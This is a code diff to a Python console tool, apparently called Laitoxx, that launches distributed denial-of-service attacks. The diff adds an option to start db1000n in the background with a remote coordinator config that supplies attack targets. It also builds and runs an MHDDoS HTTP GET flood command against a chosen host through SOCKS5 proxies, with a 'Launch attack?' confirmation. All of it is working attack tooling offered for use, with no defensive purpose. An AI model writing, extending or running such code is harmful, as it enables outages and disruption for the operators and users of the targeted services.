@@ -974,6 +974,12 @@ class ConsoleApp:
         console.print("[dim]Distributed attack via proxy coordinators worldwide.[/dim]")
         console.print()
 
+        # Ask whether to use db1000n as target coordinator
+        use_db1000n = Confirm.ask(
+            "[bold]Use db1000n as target coordinator?[/bold]",
+            default=True,
+        )
+
         result = self._ask_target()
         if result is None:
             _safe_ask("[dim]Press Enter[/dim]", default="")
@@ -998,28 +1004,41 @@ class ConsoleApp:
             target_url = f"tcp://{target}:{port}"
 
         # Build proxy argument
+        proxy_arg = ""
         if self.proxies:
             console.print(f"[green]Using {proxies_count} proxies from Laitoxx[/green]")
             proxy_arg = f"socks5 {proxy_path}"
         else:
             console.print("[yellow]⚠ No proxies — using MHDDoS built-in pool[/yellow]")
-            proxy_arg = ""
 
         console.print()
         console.print(f"[bold]Launching MHDDoS + db1000n → {target}:{port}[/bold]")
         console.print(f"duration={duration}s threads={threads} proxies={proxies_count}")
+        if use_db1000n:
+            console.print(f"coordinator: db1000n (distributed targets)")
         console.print()
 
-        # Build command
-        cmd_parts = [
-            f"cd /root/MHDDoS && python3 start.py",
+        # Build the full command
+        mhddos_cmd = (
+            f"cd /root/MHDDoS && python3 start.py "
             f"GET {target_url} {threads} {duration}"
-        ]
-        if self.proxies:
-            cmd_parts.append(f"socks5 {proxy_path}")
+        )
+        if proxy_arg:
+            mhddos_cmd += f" {proxy_arg}"
 
-        mhddos_cmd = " ".join(cmd_parts)
+        # If db1000n enabled, start it in background first
+        db1000n_proc = None
+        if use_db1000n:
+            console.print("[cyan]Starting db1000n coordinator...[/cyan]")
+            db1000n_proc = subprocess.Popen(
+                ["/usr/local/bin/db1000n", "-c",
+                 "https://raw.githubusercontent.com/db1000n-coordinators/LoadTestConfig/main/config.v0.7.json"],
+                stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True
+            )
+            console.print("[green]✓ db1000n running in background[/green]")
+            console.print("[dim]Provides distributed targets from coordinators worldwide.[/dim]")
 
+        console.print()
         console.print(Panel(
             f"[bold]Command:[/bold]\n\n"
             f"  [cyan]{mhddos_cmd}[/cyan]\n\n"
@@ -1029,6 +1048,8 @@ class ConsoleApp:
         ))
 
         if not Confirm.ask("[yellow]Launch attack?[/yellow]", default=True):
+            if db1000n_proc:
+                db1000n_proc.terminate()
             _safe_ask("[dim]Press Enter to return[/dim]", default="")
             return
 
@@ -1058,6 +1079,14 @@ class ConsoleApp:
             console.print("[red]✗ MHDDoS not found at /root/MHDDoS/start.py[/red]")
         except Exception as e:
             console.print(f"[red]✗ Error: {e}[/red]")
+        finally:
+            if db1000n_proc:
+                db1000n_proc.terminate()
+                try:
+                    db1000n_proc.wait(timeout=5)
+                except subprocess.TimeoutExpired:
+                    db1000n_proc.kill()
+                console.print("[dim]db1000n coordinator stopped.[/dim]")
 
         _safe_ask("[dim]Press Enter to return[/dim]", default="")
 
